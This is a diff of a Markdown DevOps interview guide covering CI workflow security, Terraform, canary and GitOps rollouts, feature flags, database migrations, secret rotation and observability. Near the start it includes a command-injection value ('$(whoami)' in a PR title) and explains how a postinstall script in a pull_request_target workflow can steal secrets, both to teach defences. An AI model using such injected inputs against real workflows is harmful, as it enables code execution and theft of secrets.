 On a pull request, pushing a new commit makes the previous test run obsolete, so cancelling it saves CI minutes and speeds up feedback. On `main`, cancelling an in-progress `terraform apply` or Kubernetes deploy mid-flight can leave state locks held or rollouts half-finished. On `main`, queue runs (`cancel-in-progress: false`) instead.
 
 One more detail: by default only *one* run can wait in a group. If a third commit arrives while the first is deploying, the waiting second run is cancelled and replaced. For deploys of `main` this is usually fine, because the newest commit contains the older ones. When every run must happen (for example one migration per commit), set `queue: max`, which lets up to 100 runs wait in order.
-
-**Answer — safe vs unsafe workflow expression handling**
 
 ```bash
 # Safe: pass PR title through env var so bash never interprets it as code
@@ -3866,9 +3980,9 @@ printf 'PR title: %s\n' "$PR_TITLE"
 # PR title: Fix bug $(whoami)
 ```
 
-**Interview question**
+2. Find the security problems in this public workflow and rewrite it
 
-*Review this workflow of a public repository. It "only runs the tests and comments the result". Find the security problems and rewrite it.*
+Review this workflow of a public repository. It "only runs the tests and comments the result". Find the security problems and rewrite it.
 
 ```yaml
 name: PR tests
@@ -3887,6 +4001,8 @@ jobs:
           token: ${{ secrets.BOT_TOKEN }}
 ```
 
+#### 1. Separate Untrusted Code from Secrets **Stranger's code, your secrets**
+
 1. **Stranger's code with your secrets**: `pull_request_target` plus a checkout of the PR head plus `npm install`. The attacker only adds a `postinstall` script to `package.json`. This alone gives away everything.
 2. **No `permissions:` block**, so the token may have write access to the repository.
 3. **Script injection** through the PR title in `run:`.
@@ -3894,8 +4010,6 @@ jobs:
 5. **`npm install` instead of `npm ci`**, so the tests do not even run with the locked versions.
 
 **The rewrite** uses the harmless `pull_request` event: read-only token, no secrets, and the result is visible as a check without any comment. If you really need a comment, do it in a second workflow (`workflow_run`) that never runs code from the pull request.
-
-**Answer — the safe version**
 
 ```yaml
 name: PR tests
@@ -3923,6 +4037,8 @@ jobs:
 <a id="31-iac-terraform"></a>
 
 ## 31. Infrastructure as Code & Terraform for Developers
+
+### Theory
 
 - **Model** `declarative graph + state file` <!-- great -->
 - **Workflow** `plan (PR) → apply (main)` <!-- great -->
@@ -3976,7 +4092,7 @@ terraform plan -out=tfplan
 >
 > **Always read `terraform plan` output for `-/+` (destroy and replace) before approving.** Changing an attribute that cannot be changed in place on an `aws_db_instance` (like `storage_encrypted`, `username` or `availability_zone`) will **delete your production database and create an empty one**. Two guards: `prevent_destroy = true` stops the plan, but only while the block is still in the code. `deletion_protection = true` is a setting in AWS itself and also stops you when somebody removes the block.
 
-### Remote state, and changing code without destroying things
+#### Remote state, and changing code without destroying things
 
 ```hcl
 terraform {
@@ -4001,13 +4117,15 @@ terraform {
 
 **Terraform or OpenTofu?** In 2023 Terraform changed to a licence that is no longer open source, and the community continued the last open version as OpenTofu. For daily work both are nearly the same (`tofu plan`, `tofu apply`). OpenTofu adds encryption of the state file itself; Terraform adds features for HashiCorp's own platform. Do not switch back and forth between them on the same state.
 
-**Interview question**
+### Questions
 
-*Why must `terraform.tfstate` be stored in a remote backend with locking (for example S3 with `use_lockfile`) rather than committed to Git?*
+1. Why keep `terraform.tfstate` in a locked remote backend, not Git?
+
+Why must `terraform.tfstate` be stored in a remote backend with locking (for example S3 with `use_lockfile`) rather than committed to Git?
+
+#### 1. Remote State with Locking **Secrets and concurrent applies**
 
 Two reasons: **security** (the state file stores sensitive attributes like database passwords and private keys in plaintext JSON) and **concurrency** (if two developers run `terraform apply` at the same time from local state files, they create duplicate resources and corrupt state). Remote state encrypts at rest and acquires an exclusive lock during every `apply`.
-
-**Answer — inspect Terraform plan diff symbols**
 
 ```python
 plan_actions = [
@@ -4022,16 +4140,16 @@ for sym, res, note in plan_actions:
 # -/+  aws_db_instance.primary      # DANGER: destroy and recreate
 ```
 
-**Interview question**
+2. Renaming a resource plans a destroy. Get back to zero changes
 
-*You clean up the code and rename `aws_s3_bucket.uploads` to `aws_s3_bucket.order_files`. You changed only the name in the code, not the bucket. The plan says `1 to add, 0 to change, 1 to destroy`. Why, and how do you get to zero changes?*
+You clean up the code and rename `aws_s3_bucket.uploads` to `aws_s3_bucket.order_files`. You changed only the name in the code, not the bucket. The plan says `1 to add, 0 to change, 1 to destroy`. Why, and how do you get to zero changes?
+
+#### 1. Record the Move in State **Address changed, bucket did not**
 
 1. **The state maps addresses to real things.** It says "`aws_s3_bucket.uploads` is the bucket acme-orders-uploads-prod". The new code has an address that the state does not know (create) and no longer has the old one (destroy).
 2. **What an apply would do**: try to delete a bucket full of customer files. With `prevent_destroy` it fails; without it, only the fact that S3 refuses to delete non-empty buckets saves you. A database has no such luck.
 3. **Fix**: a `moved` block. It is reviewed in the same pull request and works for every colleague and every environment, unlike the manual `terraform state mv`.
 4. **When to delete the block**: after all environments have applied it once.
-
-**Answer — the plan before and after the `moved` block**
 
 ```hcl
 moved {
@@ -4039,8 +4157,6 @@ moved {
   to   = aws_s3_bucket.order_files
 }
 ```
-
-**Answer — what the plan prints**
 
 ```bash
 terraform plan        # without the moved block
@@ -4057,6 +4173,8 @@ terraform plan        # with the moved block
 <a id="32-deploy-strategies"></a>
 
 ## 32. Deployment Strategies: Rolling, Blue-Green & Canary
+
+### Theory
 
 - **Rolling** `gradual pod swap, 2 versions live` <!-- good -->
 - **Blue-Green** `instant switch, 2x peak capacity` <!-- good -->
@@ -4142,13 +4260,15 @@ kubectl argo rollouts abort checkout-api       # send all traffic back to the st
 >
 > **None of these strategies save you from a destructive database migration.** If v2 drops a column that v1 still queries, rolling back to v1 crashes immediately. Always pair deploy strategies with expand-and-contract migrations (§35).
 
-**Interview question**
+### Questions
 
-*Your team runs a high-traffic checkout API (5,000 RPS) and wants to catch production-only latency regressions before affecting all customers. Which strategy do you pick, and what metrics gate promotion?*
+1. Pick a rollout strategy that catches latency regressions early
+
+Your team runs a high-traffic checkout API (5,000 RPS) and wants to catch production-only latency regressions before affecting all customers. Which strategy do you pick, and what metrics gate promotion?
+
+#### 1. Metric-Gated Canary **Start at 5% of traffic**
 
 Pick **Canary** (`5% → 25% → 100%`) with automated metric analysis comparing the canary Pods directly against the baseline Pods on three golden signals: **5xx error rate**, **p99 latency**, and **business conversion rate** (e.g., checkout completion rate). If any metric breaches its threshold for 2 consecutive minutes, abort automatically and route 100% back to baseline.
-
-**Answer — automated canary gate decision in Python**
 
 ```javascript
 const gate = (stable, canary, { minRequests = 500 } = {}) => {
@@ -4174,17 +4294,17 @@ print("Canary decision:", "PROMOTE" if promote else "ABORT & ROLLBACK")
 # Canary decision: ABORT & ROLLBACK
 ```
 
-**Interview question**
+2. A 5% canary receives far more traffic. Is this a bug?
 
-*A team runs a canary with Argo Rollouts: 10 replicas, first step `setWeight: 5`, no traffic router configured. The dashboard shows that the canary gets about 10% of the requests, not 5%. Two days later they roll out a service with 3 replicas, and the first step hits a third of all users. Is this a bug?*
+A team runs a canary with Argo Rollouts: 10 replicas, first step `setWeight: 5`, no traffic router configured. The dashboard shows that the canary gets about 10% of the requests, not 5%. Two days later they roll out a service with 3 replicas, and the first step hits a third of all users. Is this a bug?
+
+#### 1. Count the Canary Pods **Not a bug**
 
 1. **No. Without a traffic router the only tool is the number of Pods.** The Service spreads requests evenly over all Ready Pods, so the share of the canary is the share of its Pods.
 2. **Pods are whole numbers**: 5% of 10 Pods is 0.5, rounded up to 1 canary Pod beside 9 stable ones: 10%. With 3 replicas, 1 canary beside 2 stable Pods is 33%.
 3. **The smallest possible step** without a router is one Pod. For a 1% step you would need about 100 Pods.
 4. **Fix**: let something in the request path do the split: a Gateway API route with weights, a service mesh, or a cloud load balancer. The weight then no longer depends on the number of Pods.
 5. **Also note**: a weight on *requests* means one user can meet both versions within a minute. If this is a problem (different UI, different data format), split by a header or cookie, or use a feature flag (§34).
-
-**Answer — the real share of a canary without a router**
 
 ```javascript
 // Argo Rollouts without a router: canary = ceil(replicas * weight), the rest stays stable
@@ -4200,6 +4320,8 @@ console.log(share(100, 1));   // 1 canary + 99 stable: 1%
 <a id="33-gitops"></a>
 
 ## 33. GitOps & Pull-Based Delivery
+
+### Theory
 
 - **Push CD** `CI runs kubectl apply with cluster admin creds` <!-- ok -->
 - **Pull GitOps** `Argo CD / Flux inside cluster reconciles Git` <!-- great -->
@@ -4255,7 +4377,7 @@ argocd app get orders-prod --refresh | grep -E "Sync Status|Health Status"
 >
 > **Separate your application source repo (or CI branch) from your rendered deployment manifests (or use a dedicated `deploy/` path) so CI updating an image tag does not trigger an infinite CI build loop.**
 
-### Order inside a sync, and many applications
+#### Order inside a sync, and many applications
 
 1. **Sync waves** put resources in order. The annotation `argocd.argoproj.io/sync-wave: "-1"` runs before wave `0` (the default). Argo CD waits until everything in one wave is healthy before it starts the next.
 2. **Hooks** run a Job at a fixed point: `argocd.argoproj.io/hook: PreSync` is the usual place for the "expand" database migration (§35). If the Job fails, the new version is not deployed.
@@ -4263,13 +4385,15 @@ argocd app get orders-prod --refresh | grep -E "Sync Status|Health Status"
 4. **Promotion is a Git change**: staging and production are folders. "Promote" means a pull request that copies the digest from `overlays/staging` to `overlays/prod`. Tools like Kargo automate exactly this step.
 5. **Secrets do not go into this repository in readable form.** Commit an `ExternalSecret` (§36), or an encrypted file (SOPS, Sealed Secrets).
 
-**Interview question**
+### Questions
 
-*What happens when an engineer runs `kubectl scale deployment/orders-api --replicas=10` during an incident on a cluster managed by Argo CD with `selfHeal: true`?*
+1. You scale by hand on an Argo CD cluster with `selfHeal`. What then?
+
+What happens when an engineer runs `kubectl scale deployment/orders-api --replicas=10` during an incident on a cluster managed by Argo CD with `selfHeal: true`?
+
+#### 1. Change Git, Not the Cluster **Reverted within seconds**
 
 Within seconds, Argo CD detects that live cluster state (`replicas: 10`) differs from Git (`replicas: 6`) and **automatically reverts it back to 6**! During an incident, either commit the scale-up to Git (takes 30 seconds and stays permanent/audited) or explicitly pause auto-sync in Argo CD while mitigating, then commit the fix to Git.
-
-**Answer — simulate GitOps drift detection**
 
 ```javascript
 const git = { image: "orders@sha256:aaa", replicas: 6 };
@@ -4292,17 +4416,17 @@ print("Detected drift (live -> desired):", drift)
 # Detected drift (live -> desired): {'replicas': (10, 6)}
 ```
 
-**Interview question**
+2. Pod count flaps between 3 and 9 with Argo CD and an HPA. Fix it
 
-*You add an HPA to a service that Argo CD manages with `selfHeal: true`. The manifest in Git still says `replicas: 3`. During the next traffic peak the number of Pods jumps between 3 and 9 every few seconds, and errors rise. Explain it and fix it.*
+You add an HPA to a service that Argo CD manages with `selfHeal: true`. The manifest in Git still says `replicas: 3`. During the next traffic peak the number of Pods jumps between 3 and 9 every few seconds, and errors rise. Explain it and fix it.
+
+#### 1. Give Each Field One Owner **Remove `replicas` from Git**
 
 1. **Two controllers own one field.** The HPA sets `replicas: 9` because CPU is high. Argo CD sees a difference to Git, where it says 3, and sets it back within seconds. The HPA reacts again, and so on.
 2. **Each of them works correctly.** The mistake is the configuration: a field in the desired state must have exactly one owner.
 3. **Fix**: delete the `replicas` line from the manifest in Git. Then Argo CD has no opinion about it, and the HPA is the only owner.
 4. **If the line comes from a chart you cannot change**: tell Argo CD to ignore the field with `ignoreDifferences`, together with the sync option `RespectIgnoreDifferences=true`, so that it is also ignored when a sync is applied.
 5. **The same pattern appears elsewhere**: a VPA that changes requests, a service mesh that injects a sidecar, a certificate manager that fills in a CA bundle.
-
-**Answer — ignore the field when you cannot remove it**
 
 ```yaml
 # In the Argo CD Application, under spec:
@@ -4320,6 +4444,8 @@ spec:
 <a id="34-feature-flags"></a>
 
 ## 34. Deploy Is Not Release: Feature Flags & Progressive Delivery
+
+### Theory
 
 - **Deploy** `shipping code to prod (engineering)` <!-- great -->
 - **Release** `turning feature on for users (product)` <!-- great -->
@@ -4381,7 +4507,7 @@ for uid in ("user_101", "user_102", "user_103", "user_104"):
 >
 > **Never evaluate a feature flag via a synchronous remote HTTP call on every request.** Use an SDK that caches rules in memory and streams updates asynchronously — if the flag service goes down, your app must fall back cleanly to safe defaults (`False`).
 
-### Four kinds of flags, four lifetimes
+#### Four kinds of flags, four lifetimes
 
 Not every flag is temporary. Write the kind down when you create the flag, because it decides who may change it and when it must go:
 
@@ -4392,13 +4518,15 @@ Not every flag is temporary. Write the kind down when you create the flag, becau
 
 To avoid being tied to one vendor, use the **OpenFeature** SDK in your code. It is a common API for flags (a CNCF project), and the vendor is a plug-in behind it.
 
-**Interview question**
+### Questions
 
-*Why must percentage rollouts hash `(flag_name + user_id)` rather than calling `random.random() < 0.10`?*
+1. Why must percentage rollouts hash the flag name and user ID?
+
+Why must percentage rollouts hash `(flag_name + user_id)` rather than calling `random.random() < 0.10`?
+
+#### 1. Deterministic Hash Bucketing **Sticky per user**
 
 Calling `random.random()` flips the feature on and off on every page reload for the same user, creating a broken, flickering UX and invalidating A/B metrics. Hashing `flag_name + user_id` makes bucket assignment **sticky** (consistent across reloads and Pods) while ensuring different flags don't always hit the exact same 10% of users.
-
-**Answer — verify monotonic rollout (10% users stay enabled at 50%)**
 
 ```python
 import hashlib
@@ -4413,17 +4541,17 @@ print("10% subset of 50%:", at_10.issubset(at_50), "| counts:", len(at_10), len(
 # 10% subset of 50%: True | counts: 9 44
 ```
 
-**Interview question**
+2. A kill switch takes a full minute to act. Why, and is that fine?
 
-*At 14:00:00 an operator turns the kill switch off for a broken feature. Errors do not stop immediately: they fall in steps and end at 14:01:00. Each step is a group of Pods. The flag tool promises "changes in milliseconds". Where does the minute come from, and is it acceptable?*
+At 14:00:00 an operator turns the kill switch off for a broken feature. Errors do not stop immediately: they fall in steps and end at 14:01:00. Each step is a group of Pods. The flag tool promises "changes in milliseconds". Where does the minute come from, and is it acceptable?
+
+#### 1. Check How the SDK Updates **60-second polling**
 
 1. **The SDK in each Pod keeps the rules in memory.** Evaluation must be local, because a network call per request would be slow and would make the flag service a single point of failure.
 2. **This SDK polls** every 60 seconds. Each Pod started at another moment, so each has its own rhythm: a new group of Pods learns the change every few seconds, and the slowest one after a full minute.
 3. **Streaming** is what the vendor means by milliseconds: the SDK holds an open connection and gets a push. Often a proxy or firewall closes that connection, and the SDK silently falls back to polling. Check the SDK's log.
 4. **Is it acceptable?** For a release flag, yes. For a kill switch that protects payments, no: use streaming, poll every few seconds as fallback, and export the *age of the rules* as a metric, so you can see Pods with old rules.
 5. **Do not forget caches**: if the feature's output is cached in a CDN or in Redis, the old result lives on until it expires, whatever the flag says.
-
-**Answer — when do the Pods learn about the change?**
 
 ```javascript
 const POLL = 60;
@@ -4442,6 +4570,8 @@ for (const t of [0, 15, 30, 45, 60]) console.log(`${t}s: ${Math.round(stillBroke
 <a id="35-zero-downtime-migrations"></a>
 
 ## 35. Zero-Downtime Database Migrations
+
+### Theory
 
 - **Pattern** `Expand → Migrate → Contract` <!-- great -->
 - **Never do in one step** `RENAME / DROP column` <!-- bad -->
@@ -4504,13 +4634,15 @@ print(user)   # {'id': 7, 'name': 'Ada Lovelace', 'full_name': 'Ada Lovelace'}
 >
 > **In Postgres, always set `SET lock_timeout = '2s';` at the top of every migration.** Even a fast `ALTER TABLE ADD COLUMN` needs an `ACCESS EXCLUSIVE` lock (nobody else may touch the table) for a millisecond; if a long-running analytics query is holding a read lock, your migration queues behind it — and *blocks every subsequent app query* behind your migration until it fails or completes!
 
-**Interview question**
+### Questions
 
-*Why can `ALTER TABLE orders ADD COLUMN discount INT NOT NULL DEFAULT 0` lock a table in older databases, and why is `SET lock_timeout = '2s'` still essential in current Postgres versions?*
+1. Why can adding a column still cause an outage in Postgres?
+
+Why can `ALTER TABLE orders ADD COLUMN discount INT NOT NULL DEFAULT 0` lock a table in older databases, and why is `SET lock_timeout = '2s'` still essential in current Postgres versions?
+
+#### 1. Bound the Lock Wait **Queued queries pile up**
 
 Modern Postgres (11+) adds a column with a constant `DEFAULT` in O(1) metadata time without rewriting the table — *however*, `ALTER TABLE` still must acquire an `ACCESS EXCLUSIVE` lock briefly. If an open transaction is running a slow `SELECT` on `orders`, the `ALTER TABLE` waits in the lock queue, and every new `SELECT`/`INSERT` from your web servers queues *behind* the `ALTER TABLE`, causing a full site outage. Setting `lock_timeout = '2s'` makes the migration abort safely and retry instead of queueing production traffic.
-
-**Answer — batch backfill loop without locking the table**
 
 ```javascript
 // Walk along the primary key: no OFFSET, and safe to stop and start again
@@ -4548,9 +4680,11 @@ for offset in range(0, total_rows, batch_size):
 # Batch 3: backfilled rows 2001..2500
 ```
 
-**Interview question**
+2. After a column rename, old names come back. Find the sequence
 
-*During a rename from `name` to `full_name`, version 2 writes both columns and reads `COALESCE(full_name, name)`. The rollout takes 20 minutes. Afterwards some users complain: "I changed my name and the old one came back." No error in any log. Find the sequence of events.*
+During a rename from `name` to `full_name`, version 2 writes both columns and reads `COALESCE(full_name, name)`. The rollout takes 20 minutes. Afterwards some users complain: "I changed my name and the old one came back." No error in any log. Find the sequence of events.
+
+#### 1. Trace Mixed-Version Writes **Old Pods skip new column**
 
 1. **Minute 3**: Ada saves "Ada Lovelace". A *new* Pod handles it and writes both columns.
 2. **Minute 9**: Ada changes it to "Ada King". This time an *old* Pod handles it. Old code does not know the new column, so it updates only `name`.
@@ -4558,8 +4692,6 @@ for offset in range(0, total_rows, batch_size):
 4. **Later the damage becomes permanent**: the backfill skips the row because `full_name` is already filled, and finally `name` with the correct value is dropped.
 5. **Fix**: while old Pods run, `name` is the only truth. Read `name` in this phase. Before you switch the reads, run a repair: `UPDATE … SET full_name = name WHERE full_name IS DISTINCT FROM name`.
 6. **Alternative**: a database trigger that copies `name` to `full_name` on every write. Then it does not matter which version writes.
-
-**Answer — the bug in five SQL statements**
 
 ```bash
 psql <<'SQL'
@@ -4575,16 +4707,16 @@ SQL
 #   2 | Grace    |              | Grace
 ```
 
-**Interview question**
+3. Sign-ups fail after code stops writing a column. What was skipped?
 
-*Step 5 of the same migration: you deploy code that writes only `full_name`. Every sign-up now fails with `null value in column "name" of relation "users" violates not-null constraint`. Which step was forgotten, and what is the general check that finds such mistakes before production?*
+Step 5 of the same migration: you deploy code that writes only `full_name`. Every sign-up now fails with `null value in column "name" of relation "users" violates not-null constraint`. Which step was forgotten, and what is the general check that finds such mistakes before production?
+
+#### 1. Drop the Constraint First **Old column still required**
 
 1. **The old column still has its rule.** `name` is `NOT NULL` and has no default. The new code does not fill it any more, so every `INSERT` fails. `UPDATE` statements still work, which is why a quick manual test looked fine.
 2. **Forgotten step**: `ALTER TABLE users ALTER COLUMN name DROP NOT NULL;` *before* the deploy that stops writing it. It is quick and safe.
 3. **Right now**: run this statement. It repairs the sign-up immediately, faster than a rollback.
 4. **General check**: in CI, run the tests of the *previous* release against the *new* schema, and the tests of the new release against the *old* schema. Both must pass, because both combinations exist in every rolling update.
-
-**Answer — the safe order of the last steps**
 
 ```bash
 # 1. Make sure no row is missing the new value, then forbid empty values (two short locks instead of a long one)
@@ -4608,6 +4740,8 @@ Managing production secrets and zero-downtime key rotation, instrumenting servic
 <a id="36-secrets-config"></a>
 
 ## 36. Production Configuration, Secrets & Rotation
+
+### Theory
 
 - **Rule** `never commit secrets to Git` <!-- bad -->
 - **Sync** `External Secrets Operator / Vault` <!-- great -->
@@ -4665,7 +4799,7 @@ gitleaks git --no-banner .        # the whole history; "gitleaks git --staged" i
 >
 > **Never pass secrets as CLI arguments (`--password=xyz`) or bake them into `Dockerfile` `ENV`/`ARG`.** CLI arguments are visible to every process via `ps aux` and `/proc/<pid>/cmdline`.
 
-### Database passwords: two users, not two passwords
+#### Database passwords: two users, not two passwords
 
 An API key can exist twice. A database user normally has *one* password, and changing it locks out every Pod that still has the old one. The common solution is two users with the same rights:
 
@@ -4675,13 +4809,15 @@ An API key can exist twice. A database user normally has *one* password, and cha
 4. **When no session of `orders_a` is left** (`SELECT count(*) FROM pg_stat_activity WHERE usename = 'orders_a'`), change its password too. Next time the roles are swapped.
 5. **Better still, no password at all**: AWS RDS, Google Cloud SQL and Azure can check a short-lived token of the Pod's own identity. There is nothing left to rotate or to leak.
 
-**Interview question**
+### Questions
 
-*A developer accidentally pushed a Stripe production secret key to a private GitHub repo, noticed 30 seconds later, and ran `git commit --amend && git push --force`. Is the key safe?*
+1. A secret key was force-pushed away in 30 seconds. Is it safe?
+
+A developer accidentally pushed a Stripe production secret key to a private GitHub repo, noticed 30 seconds later, and ran `git commit --amend && git push --force`. Is the key safe?
+
+#### 1. Revoke and Rotate at Once **Treat as compromised**
 
 No. Treat any secret that ever touched a remote Git server as permanently compromised: CI webhooks, GitHub's reflog/dangling commits, forks, or developer pulls may already have cached it. Immediately **revoke and rotate** the Stripe key first, then add pre-commit secret scanning (`gitleaks` / GitHub Push Protection) so it cannot happen again.
-
-**Answer — dual-key validation during rotation**
 
 ```javascript
 import { createHash, timingSafeEqual } from "node:crypto";
@@ -4715,17 +4851,17 @@ print("Old pod auth:", authenticate("key_v1_old"))   # Old pod auth: True
 print("New pod auth:", authenticate("key_v2_new"))   # New pod auth: True
 ```
 
-**Interview question**
+2. A database password rotation causes errors. When, and why?
 
-*The security team rotates the database password in AWS Secrets Manager at 10:00 and deletes the old one. External Secrets Operator is installed with `refreshInterval: 1h`; the Pods read the password from an environment variable. When do errors start, when do they end, and what is wrong with the procedure?*
+The security team rotates the database password in AWS Secrets Manager at 10:00 and deletes the old one. External Secrets Operator is installed with `refreshInterval: 1h`; the Pods read the password from an environment variable. When do errors start, when do they end, and what is wrong with the procedure?
+
+#### 1. Overlap Old and New Credentials **Old one deleted too early**
 
 1. **10:00**: the old password is invalid. Open connections keep working, because the database checks a password only when a connection is opened. So the first errors appear a little later, when the pool opens a new connection. That delay makes the cause hard to see.
 2. **Until 11:00**: ESO copies the new value into the Kubernetes Secret at its next refresh, up to an hour later.
 3. **After that still errors**: the Pods have the old value in their environment and never read it again. They recover only when they are replaced. Pods that crash and restart get the new value, so the picture is mixed.
 4. **What is wrong**: old and new were never valid at the same time. The correct order is issue → switch → *check that nobody uses the old one* → revoke.
 5. **Make the switch automatic**: a tool such as Stakater Reloader restarts a Deployment when its Secret changes, or mount the Secret as a file and let the pool read it for each new connection.
-
-**Answer — end the incident, then check who still uses the old user**
 
 ```bash
 # Copy the new value now instead of waiting for the next refresh
@@ -4740,6 +4876,8 @@ psql "$ADMIN_URL" -c "SELECT usename, count(*) FROM pg_stat_activity GROUP BY us
 <a id="37-logs-metrics"></a>
 
 ## 37. Observability I: Structured Logging & RED/USE Metrics
+
+### Theory
 
 - **Services** `RED (Rate, Errors, Duration)` <!-- great -->
 - **Resources** `USE (Utilization, Saturation, Errors)` <!-- good -->
@@ -4789,13 +4927,15 @@ curl -s http://localhost:8000/metrics | grep "^http_requests_total" | head -3
 >
 > **What interviewers probe:** "Our Datadog/Prometheus bill tripled right after your team deployed a new endpoint. What is the first thing you check?" Check for **high-cardinality metric tags/labels** — almost always someone put a `user_id`, `order_id`, `request_id`, or raw URL path containing UUIDs into a metric label.
 
-**Interview question**
+### Questions
 
-*Why can't you average the p99 latencies of 10 Pods to get the fleet-wide p99 latency?*
+1. Why can't you average the p99 latencies of 10 Pods?
+
+Why can't you average the p99 latencies of 10 Pods to get the fleet-wide p99 latency?
+
+#### 1. Sum Histogram Buckets First **Percentiles do not average**
 
 Percentiles are not mathematically additive or averageable! If 9 idle Pods have 1 request/sec at 10 ms p99 and 1 hot Pod has 1,000 requests/sec at 900 ms p99, averaging the ten p99s gives 99 ms when almost every real user is experiencing 900 ms. You must sum the raw **histogram buckets** across all Pods first, then compute `histogram_quantile(0.99, ...)` on the aggregated distribution.
-
-**Answer — calculate label cardinality explosion**
 
 ```javascript
 const series = (labels) => Object.values(labels).reduce((a, b) => a * b, 1);
@@ -4813,17 +4953,17 @@ print(f"Safe series: {safe_series} | With user_id label: {bad_series:,}")
 # Safe series: 150 | With user_id label: 7,500,000
 ```
 
-**Interview question**
+2. The p99 line is flat at 2.5 s while users wait 20 s. Why?
 
-*The dashboard shows a p99 latency of exactly `2.5 s`, as a perfectly flat line, for days. Customers report waits of 20 seconds and more. The histogram has the buckets `0.1, 0.25, 0.5, 1, 2.5`. Why is the line flat, and why is it wrong?*
+The dashboard shows a p99 latency of exactly `2.5 s`, as a perfectly flat line, for days. Customers report waits of 20 seconds and more. The histogram has the buckets `0.1, 0.25, 0.5, 1, 2.5`. Why is the line flat, and why is it wrong?
+
+#### 1. Extend the Histogram Buckets **Means 2.5 s or more**
 
 1. **A classic histogram counts per bucket.** The highest limit is 2.5 s. Everything slower falls into the last bucket, `+Inf`, which has no upper end.
 2. **When the quantile falls into `+Inf`**, Prometheus cannot interpolate. It returns the highest known limit: 2.5. So the value means "2.5 seconds **or more**".
 3. **How to recognise it**: a flat line at a value that is exactly a bucket limit.
 4. **Fix**: add buckets above, up to your timeout (5, 10, 30), and put limits close to your target. If the SLO says 300 ms, there must be a bucket limit at exactly 0.3. Or switch to native histograms.
 5. **The opposite error exists too**: with wide buckets, a p99 "of 1.9 s" can be anything between 1 and 2.5 s.
-
-**Answer — how the estimate is made**
 
 ```javascript
 // Cumulative counts, as in the _bucket series: how many requests took at most "le" seconds
@@ -4847,6 +4987,8 @@ console.log(quantile(0.99, b(slow)).toFixed(2));   // 2.50      6% of the reques
 <a id="38-tracing-otel"></a>
 
 ## 38. Observability II: Distributed Tracing & OpenTelemetry
+
+### Theory
 
 - **Standard** `OpenTelemetry (OTel)` <!-- great -->
 - **Header** `traceparent (W3C Trace Context)` <!-- great -->
@@ -4885,7 +5027,7 @@ print("Sampled flag:", parts[3] == "01")   # Sampled flag: True
 >
 > **Inject `trace_id` into every structured JSON log line.** That single field lets you click straight from a failing log error into the full distributed waterfall trace across all microservices.
 
-### Instrumenting a Node.js service
+#### Instrumenting a Node.js service
 
 1. **Start without code changes.** The auto-instrumentation package patches the usual libraries (HTTP, Express, `pg`, Redis, Kafka). It must be loaded before your app.
 2. **Configure with environment variables**, so the image stays the same in every environment.
@@ -4902,13 +5044,15 @@ export OTEL_TRACES_SAMPLER=parentbased_traceidratio OTEL_TRACES_SAMPLER_ARG=0.1 
 node --require @opentelemetry/auto-instrumentations-node/register dist/server.js
 ```
 
-**Interview question**
+### Questions
 
-*Why do high-traffic teams prefer tail-based sampling in the OpenTelemetry Collector over simple 1% head-based sampling?*
+1. Why prefer tail-based sampling over 1% head-based sampling?
+
+Why do high-traffic teams prefer tail-based sampling in the OpenTelemetry Collector over simple 1% head-based sampling?
+
+#### 1. Decide After the Outcome **Keeps errors and slow traces**
 
 With 1% head sampling, the decision to drop a trace is made *before* you know whether the request will succeed or fail — meaning you throw away 99% of your rare 500 errors and p99 latency spikes! Tail-based sampling buffers spans briefly in the Collector, keeps **100% of traces containing an error or high latency**, and samples only the boring `200 OK` fast traces down to 1%.
-
-**Answer — tail-sampling filter rule in Python**
 
 ```python
 def keep_trace(trace):
@@ -4928,16 +5072,16 @@ for t in samples:
 # Trace 19 -> keep=False
 ```
 
-**Interview question**
+2. Connect the worker's traces to the request across a queue
 
-*A trace shows `POST /orders` with all its database calls, 180 ms, everything green. The confirmation e-mail is sent by a worker that reads a queue. The worker has traces too, but they are separate: each starts with its own `trace_id`. How do you connect them, and why does it work for HTTP by itself?*
+A trace shows `POST /orders` with all its database calls, 180 ms, everything green. The confirmation e-mail is sent by a worker that reads a queue. The worker has traces too, but they are separate: each starts with its own `trace_id`. How do you connect them, and why does it work for HTTP by itself?
+
+#### 1. Carry Context in Message Headers **Queues pass no context**
 
 1. **Context travels with the call.** Inside one process the SDK keeps the current span in an async context. For HTTP the instrumentation writes the header `traceparent` on the way out and reads it on the way in. That is why HTTP "just works".
 2. **A queue message has no automatic header.** Nobody copied the context into the message, so the worker finds nothing and starts a new trace.
 3. **Fix**: write the context into the message headers when you send (`propagation.inject`) and read it when you receive (`propagation.extract`). Many Kafka and AMQP instrumentations do it for you; for SQS or your own database queue check it.
 4. **When not to make it a child**: if one worker run handles 500 messages from 500 traces, it cannot have 500 parents. Use a *span link* to each producer instead.
-
-**Answer — carry the trace through a queue**
 
 ```javascript
 import { context, propagation, trace } from "@opentelemetry/api";
@@ -4973,6 +5117,8 @@ console.log(message.headers.traceparent.split("-")[2] === producer.spanId);   //
 <a id="39-slos-alerting"></a>
 
 ## 39. SLIs, SLOs, Error Budgets & Burn-Rate Alerting
+
+### Theory
 
 - **SLI** `measured user-facing ratio` <!-- great -->
 - **SLO** `target (e.g. 99.9% over 30d)` <!-- great -->
@@ -5016,7 +5162,7 @@ for slo in (99.0, 99.9, 99.95, 99.99):
 >
 > **Every single paging alert must be actionable and linked to a runbook.** If an alert fires three times in a week and the engineer just clicks "Acknowledge" and goes back to sleep, delete or tune the alert — noisy alerts guarantee a real outage gets ignored.
 
-### Two windows for one alert
+#### Two windows for one alert
 
 A single window has a weakness. With only one hour, the alert keeps ringing for up to an hour after the problem is fixed. With only five minutes, every short peak wakes somebody. The usual solution asks both questions at once: "Is it serious?" (long window) **and** "Is it still happening?" (short window).
 
@@ -5044,13 +5190,15 @@ groups:
 
 The names such as `job:checkout_errors:ratio_rate1h` are *recording rules*: Prometheus calculates `failed / all` for each window in advance, so the alert stays cheap.
 
-**Interview question**
+### Questions
 
-*What is the difference between an SLO and an SLA, and why should your internal SLO always be stricter than your external SLA?*
+1. How do an SLO and SLA differ, and which should be stricter?
+
+What is the difference between an SLO and an SLA, and why should your internal SLO always be stricter than your external SLA?
+
+#### 1. Keep an Internal Safety Margin **Warns before refunds**
 
 An **SLA (Service Level Agreement)** is a legal/business contract with customers that carries financial penalties (refunds/credits) if breached — e.g., `99.9%`. Your internal **SLO** should be stricter (e.g., `99.95%`) so your engineering team gets warned and fixes degradation *before* you ever breach customer contracts or owe refunds.
-
-**Answer — evaluate multi-window burn-rate alert**
 
 ```javascript
 const SLO = 0.999;
@@ -5073,16 +5221,16 @@ print(f"Burn rate: {burn_rate:.1f}x -> page={burn_rate >= 14.4}")
 # Burn rate: 15.0x -> page=True
 ```
